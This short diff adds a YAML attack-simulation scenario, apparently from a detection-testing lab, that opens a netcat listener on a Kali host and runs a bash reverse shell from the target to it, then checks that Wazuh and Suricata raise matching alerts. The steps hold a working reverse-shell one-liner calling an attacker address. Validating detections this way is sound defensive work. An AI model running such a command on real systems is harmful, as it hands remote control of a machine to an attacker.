@@ -1,0 +1,10 @@
+# Shell inversé de la cible vers Kali:4444 (flux attacker-callbacks).
+id: X2
+name: Shell inversé vers l'attaquant
+techniques: [T1059.004]
+steps:
+  - { on: kali, run: "(timeout 25 nc -lnp 4444 >/dev/null 2>&1 &) ; sleep 1" }
+  - { on: target, run: "timeout 8 bash -c 'bash -i >& /dev/tcp/192.168.10.10/4444 0>&1' ; true", timeout: 20 }
+expected:
+  - { name: Wazuh 100111 shell inversé, source: wazuh, search: "index=hids_wazuh rule_id=100111", min_count: 1 }
+  - { name: Suricata 1000010 shell inversé, source: suricata, search: "index=nids_suricata event_type=alert signature_id=1000010", min_count: 1 }
